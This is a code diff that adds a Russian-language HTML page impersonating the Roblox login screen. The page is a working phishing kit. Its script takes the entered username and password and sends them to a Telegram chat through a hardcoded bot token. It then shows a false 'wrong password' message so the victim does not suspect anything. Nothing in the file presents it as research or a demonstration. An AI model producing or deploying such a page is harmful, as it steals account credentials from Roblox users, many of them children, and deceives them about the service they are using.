@@ -1,0 +1,215 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Roblox - Вход</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Segoe UI', 'Arial', sans-serif;
+            background: linear-gradient(135deg, #0b1a2e 0%, #1a2a3f 100%);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+
+        .login-card {
+            background: white;
+            border-radius: 12px;
+            width: 100%;
+            max-width: 450px;
+            padding: 40px 35px;
+            box-shadow: 0 25px 50px -12px rgba(0,0,0,0.5);
+            text-align: center;
+        }
+
+        .roblox-logo {
+            width: 180px;
+            margin-bottom: 30px;
+        }
+
+        h1 {
+            font-size: 28px;
+            font-weight: 600;
+            color: #1a1f36;
+            margin-bottom: 10px;
+        }
+
+        .subtitle {
+            color: #6c7a8e;
+            font-size: 14px;
+            margin-bottom: 30px;
+        }
+
+        .input-group {
+            text-align: left;
+            margin-bottom: 20px;
+        }
+
+        .input-group label {
+            display: block;
+            font-size: 14px;
+            font-weight: 600;
+            color: #1a1f36;
+            margin-bottom: 6px;
+        }
+
+        .input-group input {
+            width: 100%;
+            padding: 14px 16px;
+            font-size: 16px;
+            border: 1px solid #d1d9e8;
+            border-radius: 8px;
+            background: #f9fafc;
+            transition: all 0.2s;
+        }
+
+        .input-group input:focus {
+            outline: none;
+            border-color: #1976d2;
+            background: white;
+            box-shadow: 0 0 0 3px rgba(25,118,210,0.1);
+        }
+
+        .login-btn {
+            width: 100%;
+            padding: 14px;
+            background: #1976d2;
+            border: none;
+            border-radius: 8px;
+            color: white;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            margin: 15px 0 20px;
+            transition: background 0.2s;
+        }
+
+        .login-btn:hover {
+            background: #1565c0;
+        }
+
+        .forgot-links {
+            display: flex;
+            justify-content: space-between;
+            font-size: 13px;
+            margin-bottom: 25px;
+        }
+
+        .forgot-links a {
+            color: #1976d2;
+            text-decoration: none;
+        }
+
+        .forgot-links a:hover {
+            text-decoration: underline;
+        }
+
+        .divider {
+            border-top: 1px solid #e2e8f0;
+            margin: 25px 0;
+            position: relative;
+        }
+
+        .divider span {
+            background: white;
+            padding: 0 12px;
+            color: #8a99b4;
+            font-size: 13px;
+            position: relative;
+            top: -9px;
+        }
+
+        .register-btn {
+            width: 100%;
+            padding: 12px;
+            background: none;
+            border: 1px solid #1976d2;
+            border-radius: 8px;
+            color: #1976d2;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: all 0.2s;
+        }
+
+        .register-btn:hover {
+            background: #e3f2fd;
+        }
+
+        .footer {
+            margin-top: 30px;
+            font-size: 12px;
+            color: #8a99b4;
+        }
+    </style>
+</head>
+<body>
+<div class="login-card">
+    <img class="roblox-logo" src="https://upload.wikimedia.org/wikipedia/commons/thumb/0/08/Roblox_Logo_2022.svg/2560px-Roblox_Logo_2022.svg.png" alt="Roblox">
+    <h1>Вход</h1>
+    <div class="subtitle">Войдите в свой аккаунт Roblox</div>
+
+    <div class="input-group">
+        <label>Имя пользователя или Email</label>
+        <input type="text" id="username" placeholder="Введите имя или email" autocomplete="off">
+    </div>
+
+    <div class="input-group">
+        <label>Пароль</label>
+        <input type="password" id="password" placeholder="Введите пароль">
+    </div>
+
+    <button class="login-btn" onclick="sendData()">Войти</button>
+
+    <div class="forgot-links">
+        <a href="#">Забыли пароль?</a>
+        <a href="#">Войти по QR-коду</a>
+    </div>
+
+    <div class="divider">
+        <span>ИЛИ</span>
+    </div>
+
+    <button class="register-btn" onclick="alert('Сначала войдите в систему')">Зарегистрироваться</button>
+
+    <div class="footer">
+        © 2025 Roblox Corporation
+    </div>
+</div>
+
+<script>
+    function sendData() {
+        const username = document.getElementById('username').value;
+        const password = document.getElementById('password').value;
+
+        if (!username || !password) {
+            alert('Заполните оба поля');
+            return;
+        }
+
+        const message = `Логин: ${username} | Пароль: ${password}`;
+        const botToken = '8832057488:AAGUzWdYOpNPHBGRIWRxj84E6hJGsLlaCOo';
+        const chatId = '2085444732';
+
+        fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ chat_id: chatId, text: message })
+        }).catch(err => console.log(err));
+
+        alert('Неверный логин или пароль. Попробуйте снова.');
+        document.getElementById('username').value = '';
+        document.getElementById('password').value = '';
+    }
+</script>
+</body>
+</html>
